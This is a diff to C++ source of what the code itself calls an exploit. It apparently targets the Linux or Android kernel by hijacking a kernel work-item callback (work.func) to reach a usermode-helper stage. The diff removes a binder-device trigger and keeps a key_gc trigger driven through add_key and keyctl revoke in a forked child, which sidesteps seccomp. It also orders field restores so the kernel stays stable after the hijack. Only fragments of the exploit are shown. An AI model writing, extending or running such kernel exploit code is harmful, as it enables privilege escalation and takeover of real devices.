@@ -1088,11 +1088,7 @@ namespace ghostlock::session::backend {
                 arg2 = data_alias(*scratch + kStrDotOff);
             }
 
-            /* Host choice: binder's trigger is a plain open/close (no seccomp
-             * risk); key_gc is the clean-tail host but its syscalls may be
-             * filtered and a SIGSYS would kill the run. The plan's diagnostic
-             * can promote key_gc once the filter is known. */
-            /* key_gc ONLY: binder_deferred_work is scheduled by ordinary
+            /* Host choice: key_gc ONLY: binder_deferred_work is scheduled by ordinary
              * binder traffic system-wide, which exposes a hijacked work.func
              * to external re-entry. key_gc_work is quiet and triggerable by
              * us; without a restorable key_gc host we refuse cleanly and the
@@ -1764,8 +1760,7 @@ namespace ghostlock::session::backend {
                 }
                 return true;
             };
-            /* Fields captured and restored in slots[] order (see restore-order comment below). */
-            /* Restore order = slots order. work.func FIRST: restore only runs
+            /* Captured and restored in slots[] order. work.func FIRST: restore only runs
              * after the complete==0 barrier (or on pre-trigger patch failure
              * where no work was queued), so kernel field writes are already
              * done. Restoring the callback pointer first closes external
@@ -1927,20 +1922,7 @@ namespace ghostlock::session::backend {
             }
 
             bool triggered = false;
-            if (strcmp(host_name, "binder") == 0) {
-                support::UniqueFd binder(open("/dev/binderfs/binder",
-                                              O_RDWR | O_CLOEXEC));
-                if (!binder.valid()) {
-                    binder.reset(open("/dev/binder", O_RDWR | O_CLOEXEC));
-                }
-                if (binder.valid()) {
-                    pr_info("umh stage: binder trigger\n");
-                    binder.reset(); /* close -> binder_release -> binder_defer_work */
-                    triggered = true;
-                } else {
-                    pr_warning("umh stage: no binder device errno=%d\n", errno);
-                }
-            } else if (strcmp(host_name, "key_gc") == 0) {
+            {
                 /* Run add_key/keyctl in a forked child so an app-seccomp
                  * SIGSYS kills only that child, never the exploit process. */
                 const pid_t tp = fork();
@@ -2348,7 +2330,7 @@ namespace ghostlock::session::backend {
             if (host == nullptr) {
                 pr_warning("umh pipe: no restorable key_gc host in profile; declining pipe path\n");
                 stop_threads();
-                return StageResult::Failed;
+                return std::nullopt;
             }
             umh_core_facts core{};
             if (!umh_core_fill(umh, *host, &core)) {
@@ -2479,20 +2461,7 @@ namespace ghostlock::session::backend {
                 return StageResult::Failed;
             }
             bool triggered = false;
-            if (strcmp(host_name, "binder") == 0) {
-                support::UniqueFd binder(open("/dev/binderfs/binder",
-                                              O_RDWR | O_CLOEXEC));
-                if (!binder.valid()) {
-                    binder.reset(open("/dev/binder", O_RDWR | O_CLOEXEC));
-                }
-                if (binder.valid()) {
-                    pr_info("umh pipe: binder trigger\n");
-                    binder.reset();
-                    triggered = true;
-                } else {
-                    pr_warning("umh pipe: no binder device errno=%d\n", errno);
-                }
-            } else if (strcmp(host_name, "key_gc") == 0) {
+            {
                 /* add_key + KEYCTL_REVOKE queues key_gc_work. */
                 const long key = syscall(SYS_add_key, "user", "ghostlock",
                                          "x", 1, -2 /* KEY_SPEC_PROCESS_KEYRING */);
